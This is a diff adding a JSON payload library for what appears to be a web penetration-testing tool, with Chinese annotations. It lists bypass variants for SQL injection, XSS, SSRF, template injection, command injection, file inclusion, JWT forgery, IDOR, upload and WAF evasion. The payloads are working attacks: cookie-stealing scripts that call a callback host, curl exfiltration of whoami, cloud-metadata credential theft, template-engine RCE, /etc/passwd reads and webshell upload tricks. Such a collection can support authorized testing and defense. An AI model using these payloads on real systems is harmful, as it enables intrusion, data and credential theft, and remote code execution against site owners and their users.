@@ -1,0 +1,129 @@
+[
+  {
+    "id": "sqli",
+    "title": "SQL 注入",
+    "match": ["sqli", "sql injection", "sql", "mysql", "syntax error", "1064", "union", "postgres", "mssql", "ora-"],
+    "variants": [
+      {"axis": "encoding", "title": "URL 编码绕过简单关键字过滤", "template": "{{PARAM}}=%27%20OR%201%3D1--%20", "why": "WAF 只匹配明文空格/单引号时，URL 编码可在后端解码后恢复原语义", "expected_signal": "响应长度/状态与基线不同，或出现数据库版本/报错"},
+      {"axis": "comment", "title": "注释与空白替代", "template": "{{PARAM}}=1'/**/OR/**/1=1-- -", "why": "把空格换成注释可绕过去空格与 AND/OR 之间的关键字规则", "expected_signal": "返回全量行或条件为真时的页面变化"},
+      {"axis": "semantics", "title": "等价语义：时间盲注", "template": "{{PARAM}}=1' AND SLEEP(3)-- -  (MySQL) / 1;SELECT pg_sleep(3)-- (Postgres)", "why": "无回显时用固定延迟区分真假，绕开输出编码过滤", "expected_signal": "响应稳定延迟约 3 秒且与随机请求不符"},
+      {"axis": "error-based", "title": "报错回显提取版本", "template": "{{PARAM}}=1' AND extractvalue(1,concat(0x7e,version()))-- -", "why": "报错型注入在 UNION 被过滤时仍可带出数据", "expected_signal": "报错信息中出现 XPATH syntax error 与版本号"},
+      {"axis": "location", "title": "换传参位置：JSON body / 头", "template": "POST {{ENDPOINT}}  body: {\"{{PARAM}}\":\"1' OR '1'='1\"} ；或 Cookie: {{PARAM}}=1'--", "why": "WAF 常只检查 query 参数，JSON body 与 Cookie 可能直接进入查询", "expected_signal": "JSON 接口返回全量数据或报错"},
+      {"axis": "second-order", "title": "二阶注入：先存后查", "template": "在昵称/备注/文件名写入 1' OR 1=1-- - 后访问导出/管理页触发拼接", "why": "入库时不触发，后续后台查询时触发，可绕过入口 WAF", "expected_signal": "管理页/导出数据出现全量或异常报错"}
+    ]
+  },
+  {
+    "id": "xss",
+    "title": "跨站脚本",
+    "match": ["xss", "cross-site scripting", "script", "onerror", "html", "反射", "存储型"],
+    "variants": [
+      {"axis": "context", "title": "HTML 上下文事件处理器", "template": "{{PARAM}}=\"><svg/onload=fetch('//{{CALLBACK_HOST}}/x?c='+encodeURIComponent(document.cookie))>", "why": "用 SVG/onload 替代被过滤的 <script>，并带外验证真实执行", "expected_signal": "自控回连收到 Cookie/Referer 上下文"},
+      {"axis": "attribute", "title": "属性/JS 字符串逃逸", "template": "';fetch('//{{CALLBACK_HOST}}/x?c='+document.cookie)//", "why": "参数落在属性或 <script> 字符串时只需闭合引号", "expected_signal": "回连日志出现，页面源码显示逃逸成功"},
+      {"axis": "encoding", "title": "实体/编码变体", "template": "&lt;img src=x onerror=alert(1)&gt; 与 &#x3c;svg onload=alert(1)&#x3e; 与 \\u003cimg src=x onerror=alert(1)\\u003e", "why": "服务端二次解码或前端 innerHTML 会还原实体", "expected_signal": "DOM 中生成 img/svg 节点并触发"},
+      {"axis": "dom-sink", "title": "DOM 汇点", "template": "{{ENDPOINT}}#<img src=x onerror=fetch('//{{CALLBACK_HOST}}/x')> ；或 javascript: 伪协议放入 href", "why": "前端 location.hash/innerHTML 拼接不经服务端过滤", "expected_signal": "浏览器控制台/回连触发"},
+      {"axis": "markdown-svg", "title": "上传/评论渲染链", "template": "上传 SVG：<svg xmlns=\"http://www.w3.org/2000/svg\" onload=\"fetch('//{{CALLBACK_HOST}}/x')\"/> 或 Markdown 图片注入", "why": "文件/富文本渲染是常见存储型入口", "expected_signal": "预览或管理员查看时回连"},
+      {"axis": "csp", "title": "CSP 下的替代载荷", "template": "若无 inline script：用 <script src=\"//{{CALLBACK_HOST}}/x.js\"></script> 或 JSONP 端点；检查是否有允许的 CDN", "why": "CSP 禁止内联时可借同源 JSONP/被允许的域名", "expected_signal": "外部脚本加载或被 CSP 报告记录"}
+    ]
+  },
+  {
+    "id": "ssrf",
+    "title": "服务端请求伪造",
+    "match": ["ssrf", "server-side request", "url", "callback", "webhook", "fetch", "metadata", "redirect"],
+    "variants": [
+      {"axis": "ip-encoding", "title": "IP 进制/格式混淆", "template": "http://2130706433/  http://0x7f000001/  http://017700000001/  http://[::ffff:127.0.0.1]/  http://127.1/", "why": "黑名单只匹配 127.0.0.1 字符串时，整数/十六进制/IPv6 映射可绕过", "expected_signal": "返回本机管理页或与本地监听端口命中"},
+      {"axis": "redirect", "title": "开放重定向二次跳转", "template": "url=http://{{CALLBACK_HOST}}/r?to=http://169.254.169.254/latest/meta-data/", "why": "抓取端只校验第一跳域名，跟随 302 后进入内网", "expected_signal": "回连端出现第二跳请求或返回元数据"},
+      {"axis": "scheme", "title": "换协议 gopher/dict/file", "template": "gopher://127.0.0.1:6379/_*1%0d%0a$4%0d%0aPING%0d%0a ； file:///etc/passwd ； dict://127.0.0.1:6379/INFO", "why": "HTTP-only 校验常忽略其它 schema，可打 Redis/读本地文件", "expected_signal": "返回 PONG/文件内容或内部服务响应"},
+      {"axis": "parser", "title": "URL 解析差异", "template": "http://169.254.169.254@{{CALLBACK_HOST}}/  ； http://{{CALLBACK_HOST}}%23@169.254.169.254/ ； http://{{CALLBACK_HOST}}\\@169.254.169.254/", "why": "校验端与请求库对 @、#、反斜杠的 host 解析不一致", "expected_signal": "请求实际发往内网地址且返回内容"},
+      {"axis": "dns", "title": "DNS rebinding/短时解析", "template": "使用自控域名先解析到 {{CALLBACK_HOST}} 通过校验，再改解析为 127.0.0.1（TTL 0）", "why": "校验时解析一次、请求时再解析一次的 TOCTOU", "expected_signal": "回连后立即命中内网服务"},
+      {"axis": "metadata-v2", "title": "云元数据与 IMDSv2 token", "template": "先让 SSRF 发 PUT http://169.254.169.254/latest/api/token (header X-aws-ec2-metadata-token-ttl-seconds: 21600)，再用 gopher 带 token 读 iam/security-credentials/", "why": "IMDSv2 只要求 PUT+header，SSRF 可通过 gopher 或可控方法头完成", "expected_signal": "返回角色名/临时 AK"}
+    ]
+  },
+  {
+    "id": "ssti",
+    "title": "服务端模板注入",
+    "match": ["ssti", "template", "jinja", "twig", "freemarker", "velocity", "thymeleaf", "模板", "表达式"],
+    "variants": [
+      {"axis": "engine-probe", "title": "引擎指纹算术", "template": "{{7*7}}  ${7*7}  #{7*7}  <%= 7*7 %>  *{7*7}  {{7*'7'}}", "why": "用无害乘法区分 Jinja/Twig/Freemarker/Thymeleaf/OGNL 等引擎", "expected_signal": "返回 49/343/7777777 等计算结果"},
+      {"axis": "jinja-rce", "title": "Jinja2 读文件/执行", "template": "{{ cycler.__init__.__globals__.os.popen('id').read() }} 或 {{ config.__class__.__init__.__globals__['os'].popen('id').read() }}", "why": "确认 Jinja2 后从 globals 拿到 os 模块可执行命令", "expected_signal": "回显 uid= 或命令输出"},
+      {"axis": "twig-rce", "title": "Twig/Freemarker 调用", "template": "Twig: {{['id']|filter('system')}} ；Freemarker: <#assign ex=\"freemarker.template.utility.Execute\"?new()>${ex(\"id\")}", "why": "不同引擎用各自函数/内建对象执行命令，避免用 Jinja 载荷被语法拒绝", "expected_signal": "命令回显或 500 错误消失并返回结果"},
+      {"axis": "param-name", "title": "参数名/模板名注入", "template": "把 {{7*7}} 放到模板名、主题名、邮件模板或导出字段名中，而不是正文 {{PARAM}}", "why": "服务端可能对正文转义，但模板选择/字段名仍被拼入模板", "expected_signal": "页面/邮件中出现 49 或错误信息泄露"},
+      {"axis": "blacklist", "title": "过滤/关键字绕过", "template": "{{request['application']['__globals__']['__builtins__']['__import__']('os')['popen']('id')['read']()}} 或 attr 过滤/字符串拼接 'os'", "why": "拦截了 __globals__/os/popen 字面量时改用下标与 request 对象", "expected_signal": "回显命令结果"}
+    ]
+  },
+  {
+    "id": "command-injection",
+    "title": "OS 命令注入",
+    "match": ["command injection", "cmd", "rce", "ping", "traceroute", "system", "exec", "shell", "命令注入"],
+    "variants": [
+      {"axis": "separator", "title": "分隔符大全", "template": "{{PAYLOAD}};id  |  {{PAYLOAD}}|id  ||  {{PAYLOAD}}&&id  ||  {{PAYLOAD}}%0aid", "why": "应用只过滤 & 或 ; 时其它分隔符仍可截断执行", "expected_signal": "回显 uid=/gid= 或时间延迟"},
+      {"axis": "substitution", "title": "命令替换", "template": "$(id)  与  `id`", "why": "参数被双引号包裹时命令替换仍会执行", "expected_signal": "输出中出现 uid= 或文件名/回显中带出结果"},
+      {"axis": "space-bypass", "title": "空格/关键字绕过", "template": "cat${IFS}/etc/passwd ； c\\at /etc/passwd ； /bin/c?t /etc/passwd ； $@/bin/id", "why": "过滤空格或 cat 字面量时用 IFS、反斜杠、通配符替代", "expected_signal": "命令结果回显"},
+      {"axis": "oob", "title": "带外确认", "template": "{{PAYLOAD}};curl http://{{CALLBACK_HOST}}/$(whoami)", "why": "无回显时用 DNS/HTTP 回连确认执行与用户名", "expected_signal": "回连路径带出用户名或至少收到请求"},
+      {"axis": "argument", "title": "换注入点：文件名/图片/压缩/归档", "template": "把 $(id) 放入上传文件名、图片 EXIF、压缩包名、PDF 元数据、git 分支名", "why": "业务参数被过滤不代表文件处理工具的参数安全", "expected_signal": "处理日志或回连出现命令结果"},
+      {"axis": "blind-time", "title": "时间盲注", "template": "{{PAYLOAD}};sleep 3 或 ping -c 3 127.0.0.1", "why": "确认无回显但存在执行", "expected_signal": "响应稳定延迟约 3 秒"}
+    ]
+  },
+  {
+    "id": "lfi",
+    "title": "本地文件包含/路径穿越",
+    "match": ["lfi", "traversal", "file", "include", "readfile", "path", "../", "任意文件读取"],
+    "variants": [
+      {"axis": "baseline", "title": "基础穿越与深度", "template": "{{PARAM}}=../../../../../../etc/passwd ； Windows: ..\\..\\..\\windows\\win.ini", "why": "确认相对路径可逃出基目录", "expected_signal": "返回 root:x:0:0 或 [fonts]"},
+      {"axis": "encoding", "title": "编码/双写绕过", "template": "{{PARAM}}=..%2f..%2f..%2fetc%2fpasswd ； %252e%252e%252f ； ....//....//etc/passwd ； ..%5c", "why": "过滤器只替换一次 ../ 时双重编码/双写可恢复穿越", "expected_signal": "文件内容回显"},
+      {"axis": "wrapper", "title": "PHP wrapper", "template": "php://filter/convert.base64-encode/resource=index.php ； data://text/plain;base64,{{BASE64}} ； expect://id", "why": "无扩展名限制时 wrapper 可读源码/执行", "expected_signal": "返回 base64 源码或命令回显"},
+      {"axis": "log-session", "title": "日志/会话文件包含", "template": "在 User-Agent 写 <?php /* {{PAYLOAD}} */ ?> 后包含 ../../../../var/log/nginx/access.log 或 PHP session 文件", "why": "直接包含远程文件被禁时可包含可控本地文件", "expected_signal": "访问包含后的页面出现执行结果"},
+      {"axis": "suffix", "title": "后缀/空字节截断", "template": "{{PARAM}}=../../../../etc/passwd%00.php ； 或文件路径后加 ?、%23、../ 弥补强制后缀", "why": "应用自动追加 .php 时尝试截断/绕过后缀", "expected_signal": "读取到目标文件或返回长度变化"}
+    ]
+  },
+  {
+    "id": "auth-jwt",
+    "title": "认证与 JWT",
+    "match": ["jwt", "token", "auth", "login", "session", "cookie", "401", "bearer", "rememberme"],
+    "variants": [
+      {"axis": "alg-none", "title": "alg=none 去掉签名", "template": "header: {\"alg\":\"none\",\"typ\":\"JWT\"} + payload 保留 + 空签名 (末尾保留/去掉点)", "why": "服务端只解码不验签或错误接受 none", "expected_signal": "接口由 401 变 200 或返回管理数据"},
+      {"axis": "weak-hmac", "title": "弱 HMAC 密钥离线破解", "template": "把合法 JWT 存为 jwt.txt：hashcat -m 16500 jwt.txt rockyou.txt -r best64.rule", "why": "HS256 密钥若为弱口令可离线恢复，再任意签名", "expected_signal": "hashcat 状态 cracked 并得到密钥"},
+      {"axis": "kid", "title": "kid 路径/SQL 注入", "template": "{\"alg\":\"HS256\",\"kid\":\"../../../../dev/null\"} 用空密钥签；或 kid=' UNION SELECT 'key'-- -", "why": "kid 被拼进文件路径/SQL 时可控验签密钥", "expected_signal": "伪造 token 通过验签"},
+      {"axis": "claims", "title": "声明篡改重放", "template": "保持原签名，只改 payload 的 role/sub/email/exp；对比重新登录后的响应", "why": "测试服务端是否信任未验签声明或缓存旧声明", "expected_signal": "200 且角色/数据变化"},
+      {"axis": "jku-x5u", "title": "自控 JWKS 头部注入", "template": "{\"alg\":\"RS256\",\"jku\":\"https://{{CALLBACK_HOST}}/jwks.json\",\"kid\":\"{{KID}}\"}", "why": "服务端信任 token 里的 jku/x5u 拉取公钥时可用自签密钥通过", "expected_signal": "回连收到 JWKS 请求且伪造 token 生效"},
+      {"axis": "session", "title": "会话/登出语义", "template": "旧 refresh token 复用、改密后旧 access token 继续用、删除 Cookie 前后对比、固定 session", "why": "JWT 签名正确时仍可能存在会话生命周期缺陷", "expected_signal": "旧 token 仍可访问或可预测/固定他人会话"}
+    ]
+  },
+  {
+    "id": "idor",
+    "title": "对象/功能级越权",
+    "match": ["idor", "bola", "bopla", "403", "404", "forbidden", "object", "user_id", "role", "越权"],
+    "variants": [
+      {"axis": "location", "title": "换传参位置", "template": "query ?id=1 -> JSON body {\"id\":1} -> PATCH /users/1 -> GraphQL user(id:1)", "why": "鉴权常只在某一层/某一类参数上做", "expected_signal": "换位置后返回他人对象或写入成功"},
+      {"axis": "encoding", "title": "ID 编码与类型变体", "template": "id=01、id=1e0、id=-1、id=[1]、id={\"id\":1}、UUID 大小写/去横线/base64", "why": "类型转换或对象绑定差异可绕过归属检查", "expected_signal": "返回非本人对象或不同状态码/长度"},
+      {"axis": "batch", "title": "批量/别名并发", "template": "POST /batch {\"ids\":[1,2,3]} ；GraphQL alias: a:user(id:2){email} b:order(id:2){amount}", "why": "单对象校验可能未覆盖批量/嵌套解析", "expected_signal": "批量响应包含他人数据"},
+      {"axis": "method", "title": "方法/头覆盖", "template": "GET 被拒改 POST/PUT/PATCH；加 X-HTTP-Method-Override: GET、X-Original-URL、X-Rewrite-URL", "why": "不同方法走不同鉴权拦截器", "expected_signal": "200 返回对象或写入成功"},
+      {"axis": "indirect", "title": "改为间接标识/字段级越权", "template": "用 email/username/order_no 替代数字 id；只提交 role/is_admin/balance 字段", "why": "IDOR 防护只覆盖数字 id，属性级仍可批量赋值", "expected_signal": "能读/改他人敏感字段并回读生效"}
+    ]
+  },
+  {
+    "id": "upload",
+    "title": "文件上传绕过",
+    "match": ["upload", "multipart", "filename", "content-type", "file", "image", "上传"],
+    "variants": [
+      {"axis": "extension", "title": "扩展名变体", "template": "shell.php5 / shell.phtml / shell.PhP / shell.php.jpg / shell.php.; / shell.php%00.png / shell.php::$DATA", "why": "黑名单只拦小写 .php/.jsp 时，解析器仍可能执行其它后缀", "expected_signal": "上传成功且访问 URL 返回执行结果"},
+      {"axis": "mime", "title": "Content-Type 混淆", "template": "filename=\"shell.php\"，Part 头 Content-Type: image/png；以及反序/双 Content-Type", "why": "服务端只信客户端声明 MIME", "expected_signal": "文件按脚本解析或绕过前端白名单"},
+      {"axis": "magic", "title": "魔术字节/图片马", "template": "GIF89a;<?php /* {{PAYLOAD}} */ ?> 或 PNG 头 + 尾部脚本，再配合 LFI/解析漏洞", "why": "校验 getimagesize/文件头时保留合法图片头，脚本部分在服务端解析", "expected_signal": "上传通过且配合包含/解析执行"},
+      {"axis": "config", "title": "配置文件覆盖", "template": "上传 .htaccess（AddType application/x-httpd-php .jpg）或 .user.ini（auto_prepend_file=avatar.jpg）", "why": "允许任意文件名上传时可直接改解析规则", "expected_signal": "同目录图片后缀文件被执行"},
+      {"axis": "path", "title": "路径穿越/归档解压", "template": "filename=\"../{{WEBROOT}}/x.php\"；ZIP 内含 ../../x.php（Zip Slip）", "why": "上传目录可写但不可执行时，用路径穿越落到可执行目录", "expected_signal": "目标路径出现新文件并可访问"},
+      {"axis": "reprocess", "title": "二次渲染/元数据保留", "template": "在 EXIF Comment/ID3/XMP 中放脚本，测压缩后是否保留; 或上传 SVG/HTML 测存储型 XSS", "why": "重编码不彻底时载荷仍可存活，或改打客户端渲染", "expected_signal": "下载/访问文件时脚本触发或内容保留"}
+    ]
+  },
+  {
+    "id": "waf-bypass",
+    "title": "WAF/网关绕过（通用）",
+    "match": ["waf", "403", "406", "429", "forbidden", "blocked", "拦截", "cloudflare", "安全狗", "modsecurity"],
+    "variants": [
+      {"axis": "transfer", "title": "分块/长度混淆传输", "template": "Transfer-Encoding: chunked 发送同一 body；或 Content-Length 与实际 body 分块", "why": "WAF 与后端对分块 body 解析不一致时可能漏检", "expected_signal": "403/406 变为后端正常响应"},
+      {"axis": "content-type", "title": "换 Content-Type/方法", "template": "JSON -> application/x-www-form-urlencoded 或 multipart/form-data；POST -> PUT/PATCH 或加 X-HTTP-Method-Override", "why": "不同 Content-Type 进入不同解析器与检测规则", "expected_signal": "请求进入业务逻辑并出现原 payload 效果"},
+      {"axis": "pollution", "title": "参数污染与重复", "template": "{{PARAM}}=1&{{PARAM}}={{PAYLOAD}} ；数组 form id[]=1&id[]=payload；分号分隔", "why": "WAF 与后端取不同同名参数，一方看到正常值另一方看到恶意值", "expected_signal": "后端使用了被 WAF 忽略的那一份"},
+      {"axis": "headers", "title": "伪造入口头", "template": "X-Forwarded-For: 127.0.0.1、X-Original-URL、X-Rewrite-URL、X-Real-IP、Client-IP", "why": "白名单/内部信任只检查这些头", "expected_signal": "访问受保护路径成功或绕过封禁"},
+      {"axis": "encoding", "title": "Unicode/注释/大小写变形", "template": "UNION/**/SELECT、%u0075nion、大小写混合、全角字符、overlong UTF-8 变体", "why": "规则按字面匹配时变形可降级到后端可识别的语法", "expected_signal": "执行原语义或出现 SQL 报错"},
+      {"axis": "origin", "title": "回源/换出口", "template": "查历史 DNS/证书找源站 IP，用 Host: {{DOMAIN}} 直连回源；更换代理/出口或时间窗复测", "why": "WAF 可能只在 CDN 边缘生效，直连源站或换 IP 可绕过拦截", "expected_signal": "同请求返回正常业务响应"}
+    ]
+  }
+]
